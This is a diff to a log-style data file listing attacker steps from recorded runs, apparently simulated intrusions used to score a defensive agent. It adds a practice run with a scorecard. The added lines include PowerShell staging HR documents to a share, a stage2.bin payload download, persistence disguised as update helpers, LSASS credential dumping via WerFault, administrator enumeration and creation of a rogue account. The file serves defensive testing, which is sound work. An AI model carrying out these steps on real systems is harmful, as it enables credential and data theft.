@@ -1,4 +1,4 @@
-# Attacker steps extracted from 37 recorded runs: record _id, log time, host, step. Long commands are cut off.
+# Attacker steps extracted from 38 recorded runs: record _id, log time, host, step. Long commands are cut off.
 
 ## A1 (1307 log records that day)
    481789 11-12T00:00:00 WKS00 START OUTLOOK.EXE -> C:\Windows\System32\odbcconf.exe | odbcconf.exe /a {REGSVR C:\ProgramData\Microsoft\Windows\WER\Temp\svcexec69.rsp} | CORP\jsmith
@@ -1026,3 +1026,43 @@
    485487 11-12T09:06:05 DC01 encrypt.ps1 runs
    485548 11-12T09:08:05 WKS12 encrypt.ps1 runs
    scorecard: breached, 2 passwords exposed, 2 hosts encrypted, 11 effective and 30 off-target actions
+
+## L26 (394 log records that day; practice run, our agent started 25.3 s after the attack)
+   485275 11-12T00:00:00 SRV-WEB WEB 160.238.97.15 /portal/upload 200 Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/
+   485278 11-12T00:00:00 SRV-WEB START w3wp.exe -> powershell.exe | powershell -NoLogo -NoProfile -Command "Get-ChildItem 'C:\\Users\\HR' -Recurse -Include *.docx,*.xlsx,*.pdf | Copy-Item -Destination '\\ops-stage04\sync$'" | CORP\svc_web pid 21498
+   485282 11-12T00:56:26 zeek-sensor HTTP SRV-WEB storage.googleapis.com/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   485285 11-12T00:56:31 SRV-WEB NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485287 11-12T01:06:21 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485289 11-12T01:18:24 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485291 11-12T01:32:11 SRV-WEB NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485292 11-12T01:37:27 SRV-WEB RUNKEY \Windows\CurrentVersion\Run\\IT\AlpineUpdateHelper = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe CORP\svc_web
+   485293 11-12T01:37:27 SRV-WEB TASK \IT\AlpineUpdateHelper C:\Program Files (x86)\NVIDIA Corporation\Update\daemonu.exe CORP\svc_web
+   485295 11-12T01:41:16 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485297 11-12T01:50:04 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485298 11-12T02:37:23 SRV-WEB START powershell.exe -> WerFault.exe | WerFault.exe -u -p 672 -s 1 | NT AUTHORITY\SYSTEM pid 21675
+   485299 11-12T02:37:23 SRV-WEB LSASS WerFault.exe
+   485301 11-12T02:37:23 SRV-WEB START services.exe -> powershell.exe | powershell -NoProfile -Command "foreach ($c in $targets) { Get-LocalGroupMember -Group 'Administrators' -ComputerName $c }" | CORP\svc_web pid 21699
+   485391 11-12T00:28:39 WKS06 TASK \User\WeeklyReport C:\Windows\System32\robocopy.exe C:\Users\kpatel\Documents \\fileserver\backup$ CORP\kpatel
+   485455 11-12T04:19:37 DC01 START WmiPrvSE.exe -> MicrosoftEdgeUpdate.exe | MicrosoftEdgeUpdate.exe -svc | CORP\Administrator pid 22742
+   485457 11-12T04:19:37 DC01 RUNKEY \Windows\CurrentVersion\Run\\IT\AlpineUpdateHelper = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe CORP\Administrator
+   485459 11-12T04:19:37 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485461 11-12T04:19:37 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485463 11-12T04:19:37 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485465 11-12T04:19:37 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485467 11-12T04:19:37 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485469 11-12T04:19:37 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485473 11-12T06:15:07 zeek-sensor HTTP DC01 storage.googleapis.com/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   485475 11-12T06:15:07 DC01 RUNKEY \Windows\CurrentVersion\Run\\IT\AlpineUpdateHelper = C:\ProgramData\Microsoft\Windows Defender\Platform\UpdateService.exe CORP\Administrator
+   485476 11-12T06:15:07 DC01 TASK \IT\AlpineUpdateHelper C:\Program Files (x86)\NVIDIA Corporation\Update\daemonu.exe CORP\Administrator
+   485480 11-12T06:15:12 DC01 NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485482 11-12T06:28:36 DC01 NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485484 11-12T06:36:13 DC01 NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485486 11-12T06:43:16 DC01 NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485488 11-12T06:49:32 DC01 NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485490 11-12T07:04:00 DC01 NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485518 11-12T05:33:04 WKS13 TASK \IT\HealthCheck C:\Windows\System32\robocopy.exe C:\Users\dmurphy2\Documents \\fileserver\backup$ CORP\dmurphy2
+   485567 11-12T04:20:43 WKS07 TASK \IT\HealthCheck C:\Windows\System32\robocopy.exe C:\Users\rlopez2\Documents \\fileserver\backup$ CORP\rlopez2
+   485605 11-12T10:40:58 WKS20 TASK \User\WeeklyReport C:\Windows\System32\robocopy.exe C:\Users\mkumar2\Documents \\fileserver\backup$ CORP\mkumar2
+   sweep 31
+   485477 11-12T06:15:07 DC01 4720 creates CORP\svc_update
+   scorecard: evicted, 3 passwords exposed, 0 hosts encrypted, 10 effective and 0 off-target actions
